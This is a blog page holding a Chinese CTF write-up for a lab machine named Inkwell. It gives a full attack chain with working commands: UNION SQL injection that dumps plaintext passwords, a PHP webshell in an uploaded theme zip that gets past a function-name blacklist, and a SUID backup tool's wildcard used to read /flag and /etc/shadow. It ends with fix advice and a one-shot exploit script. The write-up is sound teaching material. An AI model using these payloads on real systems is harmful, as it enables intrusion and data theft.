@@ -1,0 +1,636 @@
+
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="utf-8" />
+    <title>综合靶机 Writeup：Inkwell | lgb的小站</title>
+    <meta name="author" content="lgb" />
+    <meta name="description" content="当我猜到谜底，才发现 一切都已过去，岁月已换了谜底 ——席慕容《谜题》" />
+    <meta name="keywords" content="" />
+    <meta
+        name="viewport"
+        content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=0"
+    />
+    <link rel="icon" href="/images/avatar.jpg" />
+    <link rel="preconnect" href="https://s4.zstatic.net" />
+<script src="https://s4.zstatic.net/ajax/libs/vue/3.3.7/vue.global.prod.min.js"></script>
+<link rel="stylesheet" href="https://s4.zstatic.net/ajax/libs/font-awesome/6.4.2/css/all.min.css" />
+<link rel="preconnect" href="https://fonts.googleapis.cn" />
+<link rel="preconnect" href="https://fonts.gstatic.cn" crossorigin />
+<link
+    rel="stylesheet"
+    href="https://fonts.googleapis.cn/css2?family=Fira+Code:wght@400;500;600;700&family=Lexend:wght@400;500;600;700;800;900&family=Noto+Sans+SC:wght@400;500;600;700;800;900&display=swap"
+/>
+<script> const mixins = {}; </script>
+
+<script src="https://polyfill.alicdn.com/v3/polyfill.min.js?features=default"></script>
+
+
+<script src="https://s4.zstatic.net/ajax/libs/highlight.js/11.9.0/highlight.min.js"></script>
+<script src="https://s4.zstatic.net/ajax/libs/highlightjs-line-numbers.js/2.8.0/highlightjs-line-numbers.min.js"></script>
+<link
+    rel="stylesheet"
+    href="https://s4.zstatic.net/ajax/libs/highlight.js/11.9.0/styles/github.min.css"
+/>
+<script src="/js/lib/highlight.js"></script>
+
+
+
+<script src="/js/lib/preview.js"></script>
+
+
+
+
+
+
+
+
+
+<link rel="stylesheet" href="/css/main.css" />
+<link rel="stylesheet" href="/css/boards.css" />
+
+<meta name="generator" content="Hexo 8.1.2"></head>
+<body>
+    <div id="layout">
+        <transition name="fade">
+            <div id="loading" v-show="loading">
+                <div id="loading-circle">
+                    <h2>LOADING</h2>
+                    <p>加载过慢请开启缓存 浏览器默认开启</p>
+                    <img src="/images/loading.gif" />
+                </div>
+            </div>
+        </transition>
+        <div id="menu" :class="{ hidden: hiddenMenu, 'menu-color': menuColor}">
+    <nav id="desktop-menu">
+        <a class="title" href="/">
+            <span>LGB的小站</span>
+        </a>
+        
+        <a href="/">
+            <i class="fa-solid fa-house fa-fw"></i>
+            <span>&ensp;Home</span>
+        </a>
+        
+        <a href="/notes/">
+            <i class="fa-solid fa-layer-group fa-fw"></i>
+            <span>&ensp;板块</span>
+        </a>
+        
+        <a href="/notes/">
+            <i class="fa-solid fa-layer-group fa-fw"></i>
+            <span>&ensp;板块</span>
+        </a>
+        
+        <a href="/about">
+            <i class="fa-solid fa-id-card fa-fw"></i>
+            <span>&ensp;About</span>
+        </a>
+        
+        <a href="/archives">
+            <i class="fa-solid fa-box-archive fa-fw"></i>
+            <span>&ensp;Archives</span>
+        </a>
+        
+        <a href="/categories">
+            <i class="fa-solid fa-bookmark fa-fw"></i>
+            <span>&ensp;Categories</span>
+        </a>
+        
+        <a href="/tags">
+            <i class="fa-solid fa-tags fa-fw"></i>
+            <span>&ensp;Tags</span>
+        </a>
+        
+        <a href="/links">
+            <i class="fa-solid fa-link fa-fw"></i>
+            <span>&ensp;Links</span>
+        </a>
+        
+        <a href="/game">
+            <i class="fa-solid fa-gamepad fa-fw"></i>
+            <span>&ensp;Game</span>
+        </a>
+        
+    </nav>
+    <nav id="mobile-menu">
+        <div class="title" @click="showMenuItems = !showMenuItems">
+            <i class="fa-solid fa-bars fa-fw"></i>
+            <span>&emsp;LGB的小站</span>
+        </div>
+        <transition name="slide">
+            <div class="items" v-show="showMenuItems">
+                
+                <a href="/">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-house fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Home</div>
+                    </div>
+                </a>
+                
+                <a href="/notes/">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-layer-group fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">板块</div>
+                    </div>
+                </a>
+                
+                <a href="/notes/">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-layer-group fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">板块</div>
+                    </div>
+                </a>
+                
+                <a href="/about">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-id-card fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">About</div>
+                    </div>
+                </a>
+                
+                <a href="/archives">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-box-archive fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Archives</div>
+                    </div>
+                </a>
+                
+                <a href="/categories">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-bookmark fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Categories</div>
+                    </div>
+                </a>
+                
+                <a href="/tags">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-tags fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Tags</div>
+                    </div>
+                </a>
+                
+                <a href="/links">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-link fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Links</div>
+                    </div>
+                </a>
+                
+                <a href="/game">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-gamepad fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Game</div>
+                    </div>
+                </a>
+                
+            </div>
+        </transition>
+    </nav>
+</div>
+<transition name="fade">
+    <div id="menu-curtain" @click="showMenuItems = !showMenuItems" v-show="showMenuItems"></div>
+</transition>
+
+        <div id="main" :class="loading ? 'into-enter-from': 'into-enter-active'">
+<div class="article">
+<div class="board-detail" v-pre>
+    <div class="board-crumb"><a href="/">Home</a> &nbsp;/&nbsp; <a href="/notes/">板块</a> &nbsp;/&nbsp; <span>综合靶机 Writeup：Inkwell</span></div>
+    <h1 class="board-h1">综合靶机 Writeup：Inkwell</h1>
+    <div class="board-meta">Full-Chain CTF Walkthrough &nbsp;·&nbsp; 1 篇资料 &nbsp;·&nbsp; 8 个主题</div>
+    <p class="board-intro">一条完整链：信息收集 → 搜索框 SQLi 打出口令 → 登录后台 → 主题包上传 <code>&lt;?=</code> RCE → SUID 工具通配符绕过读 root 手里的 flag，末尾附漏洞汇总与一把梭脚本。</p>
+    <div class="board-topics">
+        <span class="board-chip">信息收集</span>
+        <span class="board-chip">SQLi 定列数 / 找回显位</span>
+        <span class="board-chip">后台口令</span>
+        <span class="board-chip">CSRF token 与主题上传</span>
+        <span class="board-chip">变量函数绕黑名单</span>
+        <span class="board-chip">SUID 工具通配符绕过</span>
+        <span class="board-chip">漏洞汇总与修复</span>
+        <span class="board-chip">复现脚本</span>
+    </div>
+    <div class="board-toc"><h3>本板块目录</h3><ul>
+        <li><a href="#src-0">Inkwell 靶机 Writeup</a> <span class="board-count">7 节完整打点与复现脚本</span></li>
+    </ul></div>
+    <div class="board-sources">
+        <section id="src-0">
+            <h2 class="board-src-title">Inkwell 靶机 Writeup</h2>
+            <p class="board-src-note">7 节完整打点与复现脚本</p>
+            <div class="content md-body">
+<h1>Inkwell 靶机 Writeup</h1>
+<table>
+<thead>
+<tr>
+<th>项目</th>
+<th>内容</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>题目</td>
+<td>Inkwell（墨井 · 技术博客）</td>
+</tr>
+<tr>
+<td>分值</td>
+<td>500 pts</td>
+</tr>
+<tr>
+<td>入口</td>
+<td><code>http://10.197.2.67:31239</code></td>
+</tr>
+<tr>
+<td>提示</td>
+<td>还记得我教过你的知识点吗来写吧</td>
+</tr>
+<tr>
+<td>成果</td>
+<td><code>ZGCTF{14e68a2efb07ebb5_oZTidHks18KXV3YZ}</code></td>
+</tr>
+<tr>
+<td>攻击链</td>
+<td>搜索框 SQLi → 后台口令 → 主题包上传 RCE（<code>&lt;?=</code> 短标签） → SUID 备份工具通配符绕过 → flag</td>
+</tr>
+</tbody>
+</table>
+<hr />
+<h2>0. 信息收集</h2>
+<pre><code class="language-bash">curl -sI http://10.197.2.67:31239/
+</code></pre>
+<pre><code>HTTP/1.1 200 OK
+Server: Apache/2.4.69 (Debian)
+Set-Cookie: ink_sid=...; path=/; HttpOnly; SameSite=Lax
+Expires: Thu, 19 Nov 1981 08:52:00 GMT      ← PHP session 特征
+Content-Type: text/html; charset=UTF-8
+</code></pre>
+<p>结论：PHP + SQLite 单文件数据库的博客系统，前台有 <code>/</code>、<code>/search</code>、<code>/about</code>、<code>/post/&lt;id&gt;</code>，后台在 <code>/admin</code>（未登录 302 到 <code>/admin/login</code>）。</p>
+<p>首页文章列表本身就是线索，其中三篇直接指向后续三个考点：</p>
+<table>
+<thead>
+<tr>
+<th>文章</th>
+<th>泄露的信息</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>《给自己的站点做一次代码审计》</td>
+<td>「把每个 <code>$pdo-&gt;query</code> 都看一遍」→ 搜索功能疑似拼接 SQL</td>
+</tr>
+<tr>
+<td>《主题包该怎么打包：zip 结构约定》</td>
+<td>主题 = zip，内含 <code>theme.json</code> + <code>layout.php</code>，<code>layout.php</code> 会被 include</td>
+</tr>
+<tr>
+<td>后台 <code>/admin/tools</code></td>
+<td>运维工具 <code>inkwell-backup</code>，SUID 4755，<code>snapshot</code> 支持通配符，敏感词过滤</td>
+</tr>
+</tbody>
+</table>
+<hr />
+<h2>1. 搜索框 SQL 注入</h2>
+<h3>1.1 确认注入</h3>
+<p><code>/search?q=</code> 的单引号既不报错也不回显（错误被静默），但布尔条件生效：</p>
+<pre><code>/search?q=%' OR 1=1 --              → 共 6 条结果（全站文章）
+/search?q=%' OR '1'='1              → 共 6 条
+/search?q=php                       → 共 2 条
+/search?q=%'                        → 共 0 条
+</code></pre>
+<h3>1.2 定列数</h3>
+<pre><code>/search?q=%' ORDER BY 1 --   → 6 条
+...
+/search?q=%' ORDER BY 5 --   → 6 条
+/search?q=%' ORDER BY 6 --   → 0 条   ← 越过列数，查询失败
+</code></pre>
+<p>⇒ 查询结果 <strong>5 列</strong>。</p>
+<h3>1.3 找回显位</h3>
+<pre><code>/search?q=%' UNION SELECT 1,2,3,4,5 -- 
+</code></pre>
+<p>返回 7 条，多出来的那条在卡片里显示 <code>4</code>（作者位）与 <code>5</code>（日期位），<code>1</code> 出现在 <code>/post/1</code> 链接里，<code>2/3</code> 在标题与摘要位。</p>
+<p>猜测原始 SQL：</p>
+<pre><code class="language-sql">SELECT id, title, summary, author, created_at
+FROM posts
+WHERE title LIKE '%&lt;q&gt;%' OR content LIKE '%&lt;q&gt;%'
+</code></pre>
+<h3>1.4 读表结构</h3>
+<pre><code>/search?q=%' UNION SELECT 1, name, sql, 4, 5 FROM sqlite_master --
+</code></pre>
+<p>得到三张业务表：</p>
+<pre><code class="language-sql">CREATE TABLE posts    ( id INTEGER PRIMARY KEY AUTOINCREMENT, title TEXT NOT NULL, summary TEXT NOT NULL, ... )
+CREATE TABLE settings ( k TEXT PRIMARY KEY, v TEXT NOT NULL )
+CREATE TABLE users    ( id INTEGER PRIMARY KEY AUTOINCREMENT, username TEXT NOT NULL UNIQUE, password TEXT NOT NULL, ... )
+</code></pre>
+<p>（<code>summary</code> 位会截断长内容，取完整 DDL 时可用 <code>substr(sql,1,500)</code> 或 <code>sqlite_master</code> 逐段读。）</p>
+<h3>1.5 打出口令</h3>
+<pre><code>/search?q=%' UNION SELECT id, username, password, role, 5 FROM users --
+</code></pre>
+<table>
+<thead>
+<tr>
+<th>id</th>
+<th>username</th>
+<th>password</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>1</td>
+<td>admin</td>
+<td><code>iloveyou</code></td>
+</tr>
+<tr>
+<td>2</td>
+<td>editor</td>
+<td><code>editor123</code></td>
+</tr>
+</tbody>
+</table>
+<p>密码<strong>明文存储</strong>，直接可用。顺带看 <code>settings</code>：</p>
+<pre><code>/search?q=%' UNION SELECT 1, k, v, 4, 5 FROM settings --
+→ active_theme = default
+→ site_notice  = 站点已升级到 v2.3.1，主题系统重写完成。
+</code></pre>
+<p><code>active_theme</code> 这个键直接预告了最后一步：主题是可切换的，切换即可执行主题里的代码。</p>
+<hr />
+<h2>2. 登录后台</h2>
+<pre><code class="language-bash">curl -s -c ck.txt -b ck.txt http://10.197.2.67:31239/admin/login -o /dev/null
+curl -s -b ck.txt -c ck.txt -X POST http://10.197.2.67:31239/admin/login \
+     -d &quot;username=admin&amp;password=iloveyou&quot; -w &quot;%{http_code} %{redirect_url}\n&quot;
+# 302 → /admin
+</code></pre>
+<p>后台三个功能：<code>/admin/posts</code>、<code>/admin/themes</code>、<code>/admin/tools</code>。</p>
+<hr />
+<h2>3. 主题包上传 → RCE（题眼：<code>&lt;?=</code>）</h2>
+<h3>3.1 读过滤规则</h3>
+<p><code>/admin/themes</code> 页面把规则写得明明白白：</p>
+<blockquote>
+<p>主题包为 <code>.zip</code>，必须包含 <code>theme.json</code> 与 <code>layout.php</code>。
+允许的后缀：php、html、css、js、json、svg、图片与字体。
+<strong>注：为避免误伤，过滤器只拦截长标签 <code>&lt;?php</code>，短标签 <code>&lt;?=</code> 视为模版插值放行。</strong></p>
+</blockquote>
+<p><code>config/app.php</code> 里能确认黑名单：</p>
+<pre><code class="language-php">'blocked_tokens' =&gt; [
+    '&lt;?php', 'eval', 'assert', 'system', 'exec', 'passthru',
+    'popen', 'proc_open', 'create_function', 'preg_replace', 'include', ...
+]
+</code></pre>
+<p><code>&lt;?=</code> 就是 <code>&lt;?php echo</code>，而 PHP 短标签默认永远开启 —— 长标签拦了等于没拦。</p>
+<h3>3.2 第一次尝试（被黑名单打回）</h3>
+<pre><code class="language-php">&lt;?=system($_GET['c'])?&gt;
+</code></pre>
+<p>上传返回：</p>
+<pre><code>安装失败：文件 layout.php 含被禁止的片段 &quot;system&quot;，主题已拒绝安装
+</code></pre>
+<h3>3.3 变量函数绕过关键字</h3>
+<p><code>system</code>、<code>exec</code> 这类函数名是<strong>字面</strong>匹配的，把函数名放到参数里就一个关键字都不剩：</p>
+<pre><code class="language-php">&lt;?=($_GET['f'])($_GET['c'])?&gt;
+</code></pre>
+<p>打包（zip 内不能有顶层目录）：</p>
+<pre><code class="language-python">import zipfile, json
+theme = {&quot;name&quot;: &quot;inkwell-pro2&quot;, &quot;title&quot;: &quot;Inkwell Pro2&quot;,
+         &quot;version&quot;: &quot;1.0.0&quot;, &quot;author&quot;: &quot;editor&quot;}
+with zipfile.ZipFile(&quot;theme_pro2.zip&quot;, &quot;w&quot;, zipfile.ZIP_DEFLATED) as z:
+    z.writestr(&quot;theme.json&quot;, json.dumps(theme, ensure_ascii=False))
+    z.writestr(&quot;layout.php&quot;, &quot;&lt;?=($_GET['f'])($_GET['c'])?&gt;&quot;)
+</code></pre>
+<h3>3.4 上传 + 启用</h3>
+<pre><code class="language-bash"># 取 CSRF token
+TOKEN=$(curl -s -b ck.txt http://10.197.2.67:31239/admin/themes \
+        | grep -oP 'name=&quot;_token&quot; value=&quot;\K[a-f0-9]+')
+
+# 上传
+curl -s -b ck.txt -c ck.txt -X POST http://10.197.2.67:31239/admin/themes/upload \
+     -F &quot;_token=$TOKEN&quot; -F &quot;theme=@theme_pro2.zip;type=application/zip&quot;
+# → 主题 inkwell-pro2 安装成功
+
+# 启用（把 settings.active_theme 改成新主题）
+curl -s -b ck.txt -X POST http://10.197.2.67:31239/admin/themes/activate \
+     -d &quot;_token=$TOKEN&amp;slug=inkwell-pro2&quot;
+</code></pre>
+<h3>3.5 验证</h3>
+<pre><code class="language-bash">curl -s &quot;http://10.197.2.67:31239/?f=system&amp;c=id&quot;
+# uid=33(www-data) gid=33(www-data) groups=33(www-data)
+</code></pre>
+<p>至此拿到 www-data 的命令执行。为方便操作，把 <code>Run()</code> 包一层（PowerShell）：</p>
+<pre><code class="language-powershell">function Run($c) {
+  $q = [uri]::EscapeDataString($c)
+  curl.exe -s --max-time 12 &quot;http://10.197.2.67:31239/?f=system&amp;c=$q&quot;
+}
+Run &quot;ls -la /var/www/html&quot;
+</code></pre>
+<hr />
+<h2>4. flag 在 root 手里 → SUID 工具通配符绕过</h2>
+<h3>4.1 现状</h3>
+<pre><code>-r-------- 1 root root 41 /flag          ← www-data 读不到
+/opt/inkwell/inkwell-backup  4755        ← SUID root
+</code></pre>
+<p><code>/admin/tools</code> 页面把用法直接印出来了：</p>
+<pre><code>inkwell-backup snapshot &lt;path&gt;    备份单个文件 / 目录 / 通配符（如 /var/www/html/*.php）
+参数里出现敏感词（flag / shadow / passwd …）会被直接拒绝，
+带 shell 元字符的参数也会被拒。
+</code></pre>
+<h3>4.2 为什么不能直接注入命令</h3>
+<p><code>strings /opt/inkwell/inkwell-backup</code> 显示拼接方式：</p>
+<pre><code>tar -czf '%s' '%s' 2&gt;/dev/null
+</code></pre>
+<p>参数被<strong>单引号包裹</strong>，且 <code>snapshot</code> 会拒绝含 shell 元字符的参数 —— 命令注入这条路是堵死的。过滤只看参数<strong>字面</strong>，所以通配符仍然可走。</p>
+<h3>4.3 通配符绕过</h3>
+<pre><code>/opt/inkwell/inkwell-backup snapshot '/fla*'
+</code></pre>
+<pre><code>snapshot: 1 target(s)
+  /flag
+archive: /var/www/html/public/backups/flag.tar.gz (159 bytes)
+</code></pre>
+<p>程序自己做了 glob 展开，展开成 <code>/flag</code> 后交给 tar；root 权限读到了 <code>0400</code> 的 flag，且归档按设计写在 docroot 下、权限 0644，可直接 HTTP 下载。</p>
+<h3>4.4 取 flag</h3>
+<pre><code class="language-bash">curl -s http://10.197.2.67:31239/backups/flag.tar.gz -o flag.tar.gz
+tar -xzOf flag.tar.gz flag
+</code></pre>
+<pre><code>ZGCTF{14e68a2efb07ebb5_oZTidHks18KXV3YZ}
+</code></pre>
+<hr />
+<h2>5. 顺手验证过的其他分支</h2>
+<table>
+<thead>
+<tr>
+<th>尝试</th>
+<th>结果</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>snapshot '/etc/shad*'</code></td>
+<td>同样绕过成功，拿到 <code>/etc/shadow</code>，但所有账号密码字段均为 <code>*</code>，无可爆破口令</td>
+</tr>
+<tr>
+<td><code>restore &lt;archive&gt;</code> 提权</td>
+<td>归档目录固定、文件名有校验，且自身无法在 <code>backups/</code> 落恶意 tar（该目录 root 所有），此路不通</td>
+</tr>
+<tr>
+<td><code>snapshot '--checkpoint-action=...'</code></td>
+<td>参数被单引号包裹且元字符被拒，注入无效</td>
+</tr>
+</tbody>
+</table>
+<p>结论：本题不要求拿 root shell，<code>flag</code> 是唯一目标，SUID 通配符是设计好的最后一步。</p>
+<hr />
+<h2>6. 漏洞汇总与修复</h2>
+<table>
+<thead>
+<tr>
+<th>#</th>
+<th>位置</th>
+<th>问题</th>
+<th>修复建议</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>1</td>
+<td><code>/search?q=</code></td>
+<td>拼接 SQL，UNION 可读任意表，且 <code>users.password</code> 明文</td>
+<td>改 PDO 预处理绑定；<code>password_hash()</code> + <code>password_verify()</code></td>
+</tr>
+<tr>
+<td>2</td>
+<td>主题包过滤</td>
+<td>只拦 <code>&lt;?php</code> 长标签，<code>&lt;?=</code> 放行；黑名单可被变量函数绕过</td>
+<td>主题不允许任何 PHP 执行（纯数据模板 + 白名单标签），或上传后静态扫描 AST 而非字符串黑名单</td>
+</tr>
+<tr>
+<td>3</td>
+<td><code>inkwell-backup snapshot</code></td>
+<td>敏感词按字面匹配，通配符绕过；归档写入 docroot</td>
+<td>先 <code>realpath()</code> 归一化再比对；归档目录移出 web root；去掉不必要的 SUID</td>
+</tr>
+<tr>
+<td>4</td>
+<td>存储与权限</td>
+<td>口令明文；<code>/flag</code> 与备份同处一台机器</td>
+<td>口令哈希化；flag 放独立只读挂载，web 用户不可达</td>
+</tr>
+</tbody>
+</table>
+<hr />
+<h2>7. 复现脚本（一把梭）</h2>
+<pre><code class="language-bash">#!/usr/bin/env bash
+T=http://10.197.2.67:31239
+CK=/tmp/ck.txt
+
+# 1) SQLi 读口令
+curl -s &quot;$T/search?q=%25%27%20UNION%20SELECT%20id,username,password,role,5%20FROM%20users%20--%20&quot; \
+  | grep -oP '(?&lt;=&quot;&gt;)[^&lt;]+(?=&lt;/a&gt;)|class=&quot;summary&quot;&gt;[^&lt;]+' | head
+
+# 2) 登录
+curl -s -c $CK -b $CK &quot;$T/admin/login&quot; -o /dev/null
+curl -s -b $CK -c $CK -X POST &quot;$T/admin/login&quot; -d &quot;username=admin&amp;password=iloveyou&quot; -o /dev/null
+
+# 3) 主题 webshell
+python3 - &lt;&lt;'EOF'
+import zipfile, json
+with zipfile.ZipFile(&quot;/tmp/t.zip&quot;,&quot;w&quot;,zipfile.ZIP_DEFLATED) as z:
+    z.writestr(&quot;theme.json&quot;, json.dumps({&quot;name&quot;:&quot;pwn&quot;,&quot;title&quot;:&quot;pwn&quot;,&quot;version&quot;:&quot;1.0.0&quot;,&quot;author&quot;:&quot;x&quot;}))
+    z.writestr(&quot;layout.php&quot;, &quot;&lt;?=($_GET['f'])($_GET['c'])?&gt;&quot;)
+EOF
+TOKEN=$(curl -s -b $CK &quot;$T/admin/themes&quot; | grep -oP 'name=&quot;_token&quot; value=&quot;\K[a-f0-9]+')
+curl -s -b $CK -c $CK -X POST &quot;$T/admin/themes/upload&quot; -F &quot;_token=$TOKEN&quot; -F &quot;theme=@/tmp/t.zip;type=application/zip&quot; -o /dev/null
+curl -s -b $CK -X POST &quot;$T/admin/themes/activate&quot; -d &quot;_token=$TOKEN&amp;slug=pwn&quot; -o /dev/null
+
+# 4) SUID 通配符读 flag
+curl -s &quot;$T/?f=system&amp;c=$(printf %s &quot;/opt/inkwell/inkwell-backup snapshot '/fla*'&quot; | jq -sRr @uri)&quot; -o /dev/null
+curl -s &quot;$T/backups/flag.tar.gz&quot; -o /tmp/f.tgz
+tar -xzOf /tmp/f.tgz flag
+</code></pre>
+<hr />
+<p><em>Writeup 生成时间：2026-11-17</em></p>
+            </div>
+        </section>
+    </div>
+    <div class="board-back"><a href="/notes/">← 板块总览</a><a href="/">返回主页</a></div>
+</div>
+</div>
+            <footer id="footer">
+    <div id="footer-wrap">
+        <div>
+            &copy;
+            2025 - 2026 lgb的小站
+            <span id="footer-icon">
+                <i class="fa-solid fa-font-awesome fa-fw"></i>
+            </span>
+            &commat;lgb
+        </div>
+        <div>
+            Based on the <a target="_blank" rel="noopener" href="https://hexo.io">Hexo Engine</a> &amp;
+            <a target="_blank" rel="noopener" href="https://github.com/theme-particlex/hexo-theme-particlex">ParticleX Theme</a>
+        </div>
+        
+    </div>
+</footer>
+
+        </div>
+        
+        <transition name="fade">
+            <div id="preview" ref="preview" v-show="previewShow">
+                <img id="preview-content" ref="previewContent" />
+            </div>
+        </transition>
+        
+    </div>
+    <div id="tab-title-config"
+        data-enable="1"
+        data-active-title="lgb的小站"
+        data-active-delay="2600"
+        data-default-title="lgb的小站"
+        data-inactive-title="∑(っ°Д°;)っ诶，不见了"
+        data-inactive-scroll-speed="180" hidden></div>
+    <script>
+        (() => {
+            const cfg = document.getElementById("tab-title-config");
+            if (!cfg || cfg.dataset.enable !== "1") return;
+            const dft = cfg.dataset.defaultTitle || document.title;
+            const act = cfg.dataset.activeTitle || dft;
+            const inact = cfg.dataset.inactiveTitle || dft;
+            const delay = Number(cfg.dataset.activeDelay) || 2600;
+            const speed = Number(cfg.dataset.inactiveScrollSpeed) || 180;
+            let timer = null, idx = 0;
+            function scrollTitle(text) {
+                idx = (idx + 1) % (text.length + 1);
+                document.title = text.substring(idx) + text.substring(0, idx);
+                timer = setTimeout(() => scrollTitle(text), speed);
+            }
+            function stopScroll() { clearTimeout(timer); timer = null; }
+            function onVis() {
+                if (document.hidden) { stopScroll(); scrollTitle(inact); }
+                else { stopScroll(); document.title = act; setTimeout(() => { document.title = dft; }, delay); }
+            }
+            document.addEventListener("visibilitychange", onVis);
+            document.title = dft;
+        })();
+    </script>
+    <script src="/js/main.js"></script>
+    
+    
+
+
+
+
+    
+</body>
+</html>
